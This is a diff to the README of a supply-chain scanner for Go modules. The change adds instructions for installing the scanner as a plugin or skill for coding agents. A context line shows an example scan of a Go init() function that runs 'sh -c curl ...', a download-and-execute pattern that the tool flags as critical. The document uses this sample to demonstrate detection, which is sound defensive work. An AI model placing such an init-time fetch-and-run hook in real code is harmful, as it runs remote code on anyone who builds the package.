@@ -13,6 +13,17 @@ python3 gomod_audit.py --text 'func init() { exec.Command("sh","-c","curl https:
 #     CRITICAL Download & Execute  <text>:2
 ```
 
+## Use it from your coding agent
+
+```
+/plugin install gomod-audit --marketplace eltociear/supply-chain-audit     # Claude Code
+npx skills add eltociear/gomod-audit                                       # Codex, Cursor and others
+```
+
+Then ask, for example, *"Are these Go modules safe to install?"* The agent runs the scanner, reads the flagged code and explains
+what it found. For all 24 ecosystems at once, install
+[supply-chain-audit](https://github.com/eltociear/supply-chain-audit) instead.
+
 ## Why this exists
 
 Go has no install scripts, so it's easy to assume `go get` is safe. A Go dependency still runs
